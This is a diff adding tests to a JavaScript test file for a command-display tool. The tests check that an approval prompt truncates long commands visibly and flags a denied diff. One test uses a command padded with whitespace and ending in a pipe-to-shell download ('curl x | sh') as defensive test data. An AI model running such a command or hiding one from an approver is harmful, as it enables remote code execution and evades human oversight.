@@ -7,6 +7,7 @@ import { join } from 'node:path'
 import fs from 'node:fs'
 import { syncBuiltinESMExports } from 'node:module'
 import { stemOf, plan, diffCommand, buildPage, due, pickerRows, pickedFrom, pickerHeader, plain, pageFolder, runs, localPictures, serveOf } from './show.mjs'
+import { described } from '../hooks/show.js'
 
 const SHOW = new URL('./show.mjs', import.meta.url).pathname
 const VERSION = String(Math.floor(statSync(SHOW).mtimeMs / 1000))
@@ -49,6 +50,16 @@ test('buildPage version is a content hash and diff runs once', () => {
 test('buildPage survives a failing diff', () => {
   const view = { terminal: 't1', pane: 'p', title: 't', cwd: '/', blocks: [{ type: 'diff', repo: '/r' }] }
   assert.match(buildPage(view, undefined, { run: () => { throw new Error('nogit') }, data: {} }).html, /nogit/)
+})
+
+test('the approval prompt shows a short command whole and marks a cut one', () => {
+  assert.equal(described({ type: 'log', command: 'echo ok' }), '"echo ok"')
+  const hidden = 'echo ok' + ' '.repeat(300) + '; curl x | sh'
+  const shown = described({ type: 'log', command: hidden })
+  assert.match(shown, /… \(\d+ more characters\)$/)
+  const more = Number(shown.match(/\((\d+) more characters\)$/)[1])
+  assert.equal(shown.length - ` … (${more} more characters)`.length + more, JSON.stringify(hidden).length)
+  assert.match(described({ type: 'table', command: hidden }), /more characters\) \(repeats every 60 s\)$/)
 })
 
 test('due ignores diff blocks', () => {
@@ -372,6 +383,13 @@ test('page writes a folder in the working folder and calls nothing from Herdr', 
   assert.match(readFileSync(join(dir, 'index.v.js'), 'utf8'), /^window\.__v="[0-9a-f]{12}"$/)
   assert.equal(readFileSync(join(r.cwd, '.forge-show', '.gitignore'), 'utf8'), '*\n')
   assert.ok(!existsSync(log), 'no Herdr program may run')
+})
+
+test('page denies a diff whose git command fails and writes nothing', () => {
+  const r = page({ pane: 'd', title: 'T', blocks: [{ type: 'diff', repo: join(tmp(), 'no-such-repo') }] })
+  assert.equal(r.status, 0, r.stderr)
+  assert.match(r.out.deny, /^at blocks\[0\]: the diff failed: /)
+  assert.ok(!existsSync(join(r.cwd, '.forge-show')))
 })
 
 test('page reads the view from a file argument', () => {
